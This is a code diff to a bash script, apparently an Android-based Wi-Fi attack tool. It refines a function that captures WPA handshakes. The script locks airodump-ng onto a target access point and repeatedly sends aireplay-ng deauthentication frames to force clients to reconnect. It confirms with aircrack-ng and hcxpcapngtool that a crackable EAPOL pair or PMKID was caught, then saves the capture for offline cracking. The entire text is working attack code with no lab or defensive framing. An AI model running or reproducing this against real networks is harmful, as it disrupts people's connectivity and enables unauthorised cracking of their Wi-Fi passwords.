@@ -716,10 +716,19 @@ capture_hs() {   # bssid channel essid [wordlist]
     echo "[*] Target: ${essid:-<hidden>}  $bssid  ch$ch"
     echo "[*] Clients: [ ${clients:-none found} ]"
     ensure_mon "$ch"
-    echo "[*] Capturing (locked airodump + spaced deauth; stops on handshake, ~115s max)..."
+    local tb; tb=$(echo "$bssid" | tr -d ':' | tr 'ABCDEF' 'abcdef')
+    echo "[*] Capturing (locked airodump + spaced deauth; stops the instant a usable handshake is confirmed, ~115s max)..."
+    # The in-loop gate is the AUTHORITATIVE validator: aircrack's cheap "1 handshake"
+    # pre-check, then hcxpcapngtool must emit a crackable EAPOL pair/PMKID for THIS
+    # bssid. On confirm we break AND kill airodump immediately (trap also kills it if
+    # this shell dies, so airodump can never be orphaned past the loop).
     run_chroot "mkdir -p $CHROOT_HS; rm -f $CHROOT_HS/hs-*;
-        timeout 140 airodump-ng wlan0 -w $CHROOT_HS/hs --ignore-negative-one --output-format pcap -c $ch --bssid $bssid --update 2 >/dev/null 2>&1 &
-        AD=\$!; T0=\$(date +%s); END=\$((T0+115)); got=0; rnd=0;
+        timeout 125 airodump-ng wlan0 -w $CHROOT_HS/hs --ignore-negative-one --output-format pcap -c $ch --bssid $bssid --update 2 >/dev/null 2>&1 &
+        AD=\$!; trap 'kill \$AD 2>/dev/null' EXIT INT TERM;
+        confirm(){ aircrack-ng $CHROOT_HS/hs-01.cap 2>/dev/null | grep -q '1 handshake' || return 1;
+                   hcxpcapngtool -o /tmp/.ichk $CHROOT_HS/hs-01.cap >/dev/null 2>&1;
+                   awk -F'*' -v b=$tb 'tolower(\$4)==b && \$1==\"WPA\"{f=1} END{exit !f}' /tmp/.ichk 2>/dev/null; };
+        T0=\$(date +%s); END=\$((T0+115)); got=0; rnd=0;
         sleep 4;
         while [ \$(date +%s) -lt \$END ]; do
             rnd=\$((rnd+1));
@@ -727,17 +736,19 @@ capture_hs() {   # bssid channel essid [wordlist]
                 aireplay-ng --ignore-negative-one -0 4 -a $bssid -c \$c wlan0 >/dev/null 2>&1;
                 printf '\r   [cap] elapsed %3ss  deauth round %-3s  listening... ' \$(( \$(date +%s)-T0 )) \$rnd;
                 sleep 5;
-                if aircrack-ng $CHROOT_HS/hs-01.cap 2>/dev/null | grep -q '1 handshake'; then got=1; break; fi;
+                if confirm; then got=1; break; fi;
             done;
-            aireplay-ng --ignore-negative-one -0 6 -a $bssid wlan0 >/dev/null 2>&1;
             [ \$got -eq 1 ] && break;
+            aireplay-ng --ignore-negative-one -0 6 -a $bssid wlan0 >/dev/null 2>&1;
+            if confirm; then got=1; break; fi;
         done;
-        printf '\r                                                            \r';
-        kill \$AD 2>/dev/null; wait \$AD 2>/dev/null"
-    # Validate BEFORE saving (wifite): only a crackable pair/PMKID counts.
+        kill \$AD 2>/dev/null; wait \$AD 2>/dev/null;
+        if [ \$got -eq 1 ]; then printf '\r   [cap] CONFIRMED usable handshake after %ss — stopped.                 \n' \$(( \$(date +%s)-T0 ));
+        else printf '\r   [cap] no usable handshake within window.                              \n'; fi"
+    # Re-validate android-side before saving (defensive; the loop already confirmed).
     if validate_hs "$CHROOT_HS/hs-01.cap" "$bssid" "$essid" verbose; then
         mkdir -p "$SDCARD_CAP" 2>/dev/null
-        nm=$(echo "${essid:-net}" | tr -c 'A-Za-z0-9._-' '_' | cut -c1-24)
+        nm=$(echo "${essid:-net}" | tr -c 'A-Za-z0-9.-' '_' | tr -s '_' | sed 's/_*$//' | cut -c1-24)
         out="$SDCARD_CAP/hs_${nm}_$(echo "$bssid" | tr ':' '-')_$(date +%Y%m%d-%H%M%S).cap"
         run_chroot "wpaclean $CHROOT_HS/hs-clean.cap $CHROOT_HS/hs-01.cap >/dev/null 2>&1 || cp $CHROOT_HS/hs-01.cap $CHROOT_HS/hs-clean.cap"
         cp "$CHROOT$CHROOT_HS/hs-clean.cap" "$out" 2>/dev/null || cp "$CHROOT$CHROOT_HS/hs-01.cap" "$out" 2>/dev/null
